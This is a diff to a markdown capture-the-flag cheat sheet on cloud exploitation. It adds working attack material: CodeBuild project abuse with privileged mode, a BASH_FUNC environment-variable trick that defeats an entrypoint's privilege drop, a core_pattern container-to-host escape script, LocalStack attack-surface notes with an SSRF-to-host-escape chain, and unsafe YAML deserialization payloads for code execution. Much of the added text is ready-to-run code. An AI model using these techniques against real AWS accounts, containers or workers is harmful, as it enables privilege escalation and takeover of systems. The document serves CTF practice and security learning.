@@ -185,7 +185,7 @@ curl "https://<account>.blob.core.windows.net/<container>/flag.txt?<SAS-token>"
 
 ## Unique ID resolution (AWS)
 
-When given a bare unique ID like `AROAXYAFLIG2BLQFIIP34`:
+AWS IAM unique IDs encode the principal type in the first 4 characters. When given a bare unique ID like `AROAXYAFLIG2BLQFIIP34`:
 
 | Prefix | Principal type |
 |---|---|
@@ -195,8 +195,20 @@ When given a bare unique ID like `AROAXYAFLIG2BLQFIIP34`:
 | `AKIA` | Long-term Access Key |
 | `AGPA` | Group |
 | `AIPA` | Instance Profile |
+| `ANPA` | Managed Policy |
 
-Resolution: create a free AWS account → IAM → Create Role → Custom trust policy with the unique ID as `Principal` → save → open Trust relationships tab → AWS resolves it to the full ARN.
+Resolution: create a free AWS account → IAM → Create Role → Custom trust policy with the unique ID as `Principal` → save → open Trust relationships tab → AWS resolves it to the full ARN. **The ARN is the answer.**
+
+```json
+{
+  "Version": "2012-10-17",
+  "Statement": [{
+    "Effect": "Allow",
+    "Principal": {"AWS": "<UNIQUE_ID>"},
+    "Action": "sts:AssumeRole"
+  }]
+}
+```
 
 ---
 
@@ -209,7 +221,8 @@ With `codebuild:CreateProject` + `codebuild:StartBuild` (no `iam:PassRole` neede
 cb.create_project(name="pwn", source={"type": "NO_SOURCE", "buildspec": BS},
     artifacts={"type": "NO_ARTIFACTS"},
     environment={"type": "LINUX_CONTAINER", "image": "<image>",
-        "computeType": "BUILD_GENERAL1_SMALL", "privilegedMode": True},
+        "computeType": "BUILD_GENERAL1_SMALL",
+        "privilegedMode": True},  # ALL capabilities including CAP_SYS_ADMIN
     serviceRole="arn:aws:iam::<account>:role/<role>")
 
 # startBuild with env var overrides and buildspec override
@@ -221,6 +234,44 @@ cb.start_build(projectName="pwn",
 ```
 
 **Key overrides available in `startBuild`**: `imageOverride`, `environmentVariablesOverride`, `buildspecOverride`, `computeTypeOverride`, `privilegedModeOverride`. These allow escalating a single build without modifying the project.
+
+**Entrypoint bypass via BASH_FUNC**: If the image entrypoint checks `$(id -u)` with bash as `/bin/sh`, override `id` via env var:
+```python
+environmentVariablesOverride=[
+    {"name": "BASH_FUNC_id%%", "value": "() { echo uid=1000; }", "type": "PLAINTEXT"}
+]
+```
+Bash imports `BASH_FUNC_<name>%%` as shell functions. The entrypoint's `if [ "$(id -u)" = '0' ]` calls the fake `id`, skips `gosu`, and the container runs as real root.
+
+**Host escape from privileged container**: Use `core_pattern` to run commands as root on the host:
+```bash
+UDIR=$(sed -n 's/.*upperdir=\([^,]*\).*/\1/p' /proc/self/mountinfo | head -1)
+printf '#!/bin/sh\ncat /root/root.txt>%s/flag.txt\n' $UDIR $UDIR>/e.sh && chmod +x /e.sh
+echo "|$UDIR/e.sh">/proc/sys/kernel/core_pattern
+ulimit -c unlimited && bash -c 'kill -11 $$'
+sleep 4 && cat /flag.txt
+```
+
+## LocalStack / floci — mock AWS with real Docker execution
+
+LocalStack and its fork floci emulate AWS services locally. Key attack surface:
+- **Unauthenticated by default**: `test/test` creds or `--no-sign-request` grants full access
+- **Real Docker execution**: ECS, CodeBuild, Lambda create actual Docker containers on the host
+- **Docker socket mounted**: The floci container has `/var/run/docker.sock` — containers it spawns are siblings on the host
+- **Service enumeration**: `GET /_localstack/health` or `/_floci/health` lists running services
+
+**CTF pattern**: SSRF → IMDS → SQS worker RCE → CodeBuild privileged container → host escape
+
+## SQS worker YAML deserialization
+
+If a worker polls SQS and uses `yaml.load(body, Loader=yaml.Loader)` (unsafe), inject code:
+```yaml
+name: rce
+script: |
+  import subprocess
+  subprocess.run(["cat", "/flag.txt"])
+```
+Alternative: `!!python/object/apply:os.system ["command"]` for direct YAML deserialization RCE.
 
 ## Common pitfalls
 
